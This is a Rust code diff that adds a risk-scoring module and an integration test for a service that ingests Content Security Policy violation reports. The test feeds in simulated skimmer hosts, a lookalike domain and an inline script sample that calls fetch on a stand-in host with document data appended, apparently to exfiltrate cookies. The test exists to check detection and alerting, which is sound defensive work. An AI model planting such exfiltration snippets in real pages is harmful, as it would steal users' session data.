@@ -7,6 +7,7 @@ mod enrich;
 mod ingest;
 mod jobs;
 mod policy;
+mod risk;
 mod sentry;
 mod spread;
 mod stream;
@@ -1799,6 +1800,277 @@ mod tests {
             ] } }] }
         });
         format!("{{}}\n{{\"type\":\"event\"}}\n{event}\n").into_bytes()
+    }
+
+    /// Risk (ADR 0029): scored at ingest, only rises, alerts once, sorts, filters and merges.
+    #[tokio::test]
+    #[ignore = "needs PostgreSQL and Valkey"]
+    async fn issue_risk_end_to_end() {
+        let (db, valkey) = deps().await;
+        let (project, key) = new_project(&db).await;
+        let (st, rx) = state(db.clone(), valkey.clone());
+        let writer = tokio::spawn(ingest::writer::run(
+            rx,
+            db.clone(),
+            valkey,
+            st.ingest.clone(),
+        ));
+        let addr = spawn(st).await;
+        let (name, pw) = new_user(&db, "admin", false).await;
+        let cookie = login(addr, &name, &pw).await.cookie();
+        let mut sent = 0;
+        let mut report = async |directive: &str,
+                                blocked: &str,
+                                path: &str,
+                                sample: &str,
+                                policy: &str| {
+            let body = json!({ "csp-report": {
+                "document-uri": format!("https://shop.example.com{path}"), "blocked-uri": blocked,
+                "effective-directive": directive, "violated-directive": directive,
+                "original-policy": policy, "script-sample": sample,
+            }});
+            let r = send(
+                addr,
+                "POST",
+                &format!("/r/{key}"),
+                &[],
+                body.to_string().as_bytes(),
+            )
+            .await;
+            assert_eq!(r.status, 204, "{}", r.body);
+            sent += 1;
+            let sql = "SELECT count(*) FROM reports WHERE project_id = $1";
+            assert_eq!(wait_for(&db, sql, project, sent).await, sent);
+        };
+        let risk = async |host: &str| {
+            sqlx::query_as::<_, (i64, Option<String>, Vec<String>)>(
+                "SELECT id, risk_level, risk_reasons FROM issues WHERE project_id = $1 AND blocked_host = $2 ORDER BY id LIMIT 1",
+            )
+            .bind(project)
+            .bind(host)
+            .fetch_one(&db)
+            .await
+            .unwrap()
+        };
+        // Other tests run the global dispatcher, which moves events to deliveries in one
+        // transaction: count both. Nothing listens on the integration's port.
+        sqlx::query(
+            "WITH i AS (INSERT INTO integrations (name, kind, config, project_ids)
+                        VALUES ('risk-' || $1, 'webhook', '{\"url\":\"http://127.0.0.1:9/\"}', ARRAY[$1]) RETURNING id),
+                  r AS (INSERT INTO alert_rules (project_id, name, trigger)
+                        VALUES ($1, 'risk', 'issue.high_risk') RETURNING id)
+             INSERT INTO alert_rule_targets (rule_id, integration_id) SELECT r.id, i.id FROM r, i",
+        )
+        .bind(project)
+        .execute(&db)
+        .await
+        .unwrap();
+        let alerts = "SELECT (SELECT count(*) FROM alert_events WHERE project_id = $1 AND kind = 'issue.high_risk')
+            + (SELECT coalesce(sum((d.message->>'total')::bigint), 0)::bigint FROM alert_deliveries d
+               JOIN alert_rules r ON r.id = d.rule_id WHERE r.project_id = $1)";
+
+        // The skimmer is medium on the start page and high once it is seen on the checkout.
+        let skimmer = "https://cdn-analytics-stats.xyz/c.php";
+        report("connect-src", skimmer, "/", "", "").await;
+        let (skimmer_id, level, reasons) = risk("cdn-analytics-stats.xyz").await;
+        assert_eq!(level.as_deref(), Some("medium"), "{reasons:?}");
+        assert_eq!(scalar(&db, alerts, project).await, 0);
+        // A forged policy that allows the host does not hide it.
+        report(
+            "connect-src",
+            skimmer,
+            "/checkout",
+            "",
+            "img-src cdn-analytics-stats.xyz",
+        )
+        .await;
+        let (_, level, mut reasons) = risk("cdn-analytics-stats.xyz").await;
+        reasons.sort();
+        assert_eq!(level.as_deref(), Some("high"));
+        assert_eq!(
+            reasons,
+            ["new-host", "sensitive-page:checkout", "suspicious-tld:xyz"]
+        );
+        report("connect-src", skimmer, "/checkout", "", "").await;
+        assert_eq!(scalar(&db, alerts, project).await, 1, "one alert per issue");
+
+        report(
+            "script-src-elem",
+            "inline",
+            "/search",
+            "fetch('//xss-probe.top/c?d='+document.co",
+            "",
+        )
+        .await;
+        assert_eq!(risk("").await.1.as_deref(), Some("high"));
+        assert_eq!(scalar(&db, alerts, project).await, 2);
+
+        report(
+            "script-src-elem",
+            "https://js.stripe.com/v3/",
+            "/checkout",
+            "",
+            "",
+        )
+        .await;
+        assert_eq!(risk("js.stripe.com").await.1.as_deref(), Some("medium"));
+        report(
+            "img-src",
+            "https://cdn.example.com/a.png",
+            "/checkout",
+            "",
+            "",
+        )
+        .await;
+        let own = risk("cdn.example.com").await;
+        assert_eq!(own.1.as_deref(), Some("low"));
+        assert!(!own.2.contains(&"new-host".to_owned()), "{:?}", own.2);
+
+        // An issue from before the upgrade: no risk until its next report, its host is not new.
+        sqlx::query("UPDATE issues SET risk_level = NULL, risk_reasons = '{}' WHERE id = $1")
+            .bind(own.0)
+            .execute(&db)
+            .await
+            .unwrap();
+
+        let list = async |body: Value| {
+            let mut b = json!({ "project": project });
+            b.as_object_mut()
+                .unwrap()
+                .extend(body.as_object().unwrap().clone());
+            let r = api(addr, "POST", "/api/issues", &cookie, b).await;
+            assert_eq!(r.status, 200, "{}", r.body);
+            r.json()["items"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .map(|i| i["risk_level"].as_str().unwrap_or("none").to_owned())
+                .collect::<Vec<_>>()
+        };
+        assert_eq!(
+            list(json!({ "sort": "risk" })).await,
+            ["high", "high", "medium", "none"]
+        );
+        assert_eq!(list(json!({ "risk": ["medium"] })).await, ["medium"]);
+        assert_eq!(list(json!({})).await.len(), 4, "old clients send no risk");
+
+        // An archived issue rises without an alert.
+        report("script-src-elem", "https://quiet.net/a.js", "/", "", "").await;
+        let quiet = risk("quiet.net").await;
+        assert_eq!(quiet.1.as_deref(), Some("low"));
+        sqlx::query("UPDATE issues SET status = 'archived' WHERE id = $1")
+            .bind(quiet.0)
+            .execute(&db)
+            .await
+            .unwrap();
+        report(
+            "script-src-elem",
+            "https://quiet.net/a.js",
+            "/",
+            "new Image().src='//x'",
+            "",
+        )
+        .await;
+        assert_eq!(risk("quiet.net").await.1.as_deref(), Some("high"));
+        assert_eq!(scalar(&db, alerts, project).await, 2);
+
+        // Merge: highest level, all reasons, no alert.
+        report("script-src-elem", "https://examp1e.com/a.js", "/", "", "").await;
+        let fake = risk("examp1e.com").await;
+        assert!(
+            fake.2.contains(&"lookalike:example.com".to_owned()),
+            "{:?}",
+            fake.2
+        );
+        assert_eq!(scalar(&db, alerts, project).await, 3);
+        let into = risk("js.stripe.com").await.0;
+        let path = format!("/api/issues/{into}/merge");
+        let r = api(
+            addr,
+            "POST",
+            &path,
+            &cookie,
+            json!({ "ids": [fake.0, skimmer_id] }),
+        )
+        .await;
+        assert_eq!(r.status, 200, "{}", r.body);
+        let merged = risk("js.stripe.com").await;
+        assert_eq!(merged.1.as_deref(), Some("high"));
+        for want in [
+            "sensitive-page:checkout",
+            "suspicious-tld:xyz",
+            "lookalike:example.com",
+        ] {
+            assert!(merged.2.contains(&want.to_owned()), "{:?}", merged.2);
+        }
+        report("connect-src", skimmer, "/checkout", "", "").await;
+        assert_eq!(scalar(&db, alerts, project).await, 3);
+
+        // A forged policy in the very first report holds the level down only until a real one.
+        let forged = "https://forged.top/a.js";
+        report(
+            "script-src-elem",
+            forged,
+            "/checkout",
+            "",
+            "img-src forged.top",
+        )
+        .await;
+        assert_eq!(risk("forged.top").await.1.as_deref(), Some("low"));
+        report(
+            "script-src-elem",
+            forged,
+            "/checkout",
+            "",
+            "script-src 'self'",
+        )
+        .await;
+        let real = risk("forged.top").await;
+        assert_eq!(real.1.as_deref(), Some("high"), "{:?}", real.2);
+        assert_eq!(scalar(&db, alerts, project).await, 4);
+
+        // Reports without a policy (integrity reports never have one) do not confirm it either.
+        let bare = "https://bare.top/a.js";
+        report("script-src-elem", bare, "/checkout", "", "img-src bare.top").await;
+        assert_eq!(risk("bare.top").await.1.as_deref(), Some("low"));
+        report("script-src-elem", bare, "/checkout", "", "").await;
+        assert_eq!(risk("bare.top").await.1.as_deref(), Some("high"));
+        // Sensitive pages: defaults for every project, changed by admins, checked.
+        let ppath = format!("/api/projects/{project}");
+        let patch = async |v: Value| api(addr, "PATCH", &ppath, &cookie, v).await.status;
+        assert_eq!(patch(json!({ "sensitive_paths": ["a/b"] })).await, 400);
+        assert_eq!(patch(json!({ "sensitive_paths": [" Cart "] })).await, 204);
+        assert_eq!(
+            patch(json!({ "name": "IT" })).await,
+            204,
+            "old clients send no paths"
+        );
+        report("script-src-elem", "https://late.net/a.js", "/cart", "", "").await;
+        assert!(
+            risk("late.net")
+                .await
+                .2
+                .contains(&"sensitive-page:cart".to_owned())
+        );
+        // Many forged policies in one batch cannot push the real one past the limit.
+        let flood: Vec<Value> = (0..12)
+            .map(|n| {
+                let policy = if n < 11 { format!("img-src flood.top; x{n}") } else { "script-src 'self'".into() };
+                json!({ "type": "csp-violation", "age": 1, "url": "https://shop.example.com/cart", "body": {
+                    "documentURL": "https://shop.example.com/cart", "blockedURL": "https://flood.top/a.js",
+                    "effectiveDirective": "script-src-elem", "disposition": "enforce", "originalPolicy": policy,
+                }})
+            })
+            .collect();
+        let body = Value::Array(flood).to_string();
+        let r = send(addr, "POST", &format!("/r/{key}"), &[], body.as_bytes()).await;
+        assert_eq!(r.status, 204, "{}", r.body);
+        let done =
+            "SELECT count(*) FROM reports WHERE project_id = $1 AND blocked_host = 'flood.top'";
+        assert_eq!(wait_for(&db, done, project, 12).await, 12);
+        let flood = risk("flood.top").await;
+        assert_eq!(flood.1.as_deref(), Some("high"), "{:?}", flood.2);
+        writer.abort();
     }
 
     /// Lifecycle for every issue type (ADR 0013) through the API: resolve in next release,
